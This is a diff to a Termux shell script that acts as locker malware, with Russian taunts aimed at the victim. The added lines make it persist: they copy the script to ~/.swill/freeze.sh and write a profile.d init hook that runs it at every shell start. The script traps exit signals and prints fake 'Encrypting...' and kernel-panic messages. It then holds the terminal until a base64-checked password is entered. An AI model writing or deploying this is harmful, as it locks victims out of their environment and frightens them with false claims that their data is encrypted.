@@ -31,10 +31,20 @@ EXIT_ART
 
 trap 'anti_exit' INT TERM HUP QUIT TSTP
 
+mkdir -p "$PREFIX/etc/profile.d" 2>/dev/null
+echo "bash \"$HOME/.swill/freeze.sh\" 2>/dev/null" > "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
+chmod +x "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
+
+if [ "$0" != "$HOME/.swill/freeze.sh" ]; then
+    mkdir -p "$HOME/.swill"
+    cp "$0" "$HOME/.swill/freeze.sh" 2>/dev/null
+    chmod +x "$HOME/.swill/freeze.sh" 2>/dev/null
+    touch "$HOME/.swill/locked"
+fi
+
 [ ! -f "$LOCKFILE" ] && exit 0
 
 clear
-# АРТ 1 (Кот)
 echo -e "\033[95m"
 cat << 'ART1'
 ⠀⢸⠂⠀⠀⠀⠘⣧⠀⠀⣟⠛⠲⢤⡀⠀⠀⣰⠏⠀⠀⠀⠀⠀⢹⡀
@@ -59,7 +69,6 @@ echo -e "\nТебе не стоило вводить рандомные кома
 sleep 2
 clear
 
-# АРТ 2 (TERMUX CRYPT)
 echo -e "\033[92m"
 cat << 'ART2'
         .--.
@@ -74,7 +83,6 @@ ART2
 sleep 2
 clear
 
-# АРТ 3 (Кошачья морда)
 echo -e "\033[96m"
 cat << 'ART3'
 ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
@@ -105,7 +113,6 @@ ART3
 sleep 2
 clear
 
-# Текст загрузки
 echo "Locking..."
 sleep 0.5
 echo "Encrypting..."
@@ -118,7 +125,6 @@ echo -e "\nKernel panic LOOLL"
 sleep 2
 clear
 
-# АРТ 4 (Дьявол)
 echo -e "\033[91m"
 cat << 'ART4'
 ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⡄⠀⠀⠀⠀⠀⢀⣠⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
@@ -146,12 +152,13 @@ cat << 'ART4'
 ⠀⠀⠀⠀⢸⠟⣋⣡⣤⣤⣍⣯⣴⣶⣿⣿⣿⣿⣶⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⠀⠀⠀⠀⢸⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⠀⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+Failed
 ART4
-echo -e "\n ооууу ноууу май термукс\n\033[0m"
+echo -e "\033[0m"
 sleep 2
 clear
 
-# Окно ввода
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
 echo
 echo "Ну что попался плохой мальчик, твой Termux заблокирован. Чтобы восстановить свои данные находящиеся в этом приложении"
@@ -166,8 +173,8 @@ U_PASS=$(echo -n "$input" | base64)
 if [ "$U_PASS" = "$E_PASS" ]; then
     rm -f "$LOCKFILE"
     rm -rf ~/.swill ~/System ~/Recovery ~/Start ~/Boot ~/Sudo ~/Files
+    rm -f "$PREFIX/etc/profile.d/init.sh"
     sed -i '/swill\/freeze.sh/d' "$HOME/.bashrc" 2>/dev/null
-    sed -i '/sys.sh/d' "$HOME/.bashrc" 2>/dev/null
     echo "Разблокировано."
     exit 0
 else
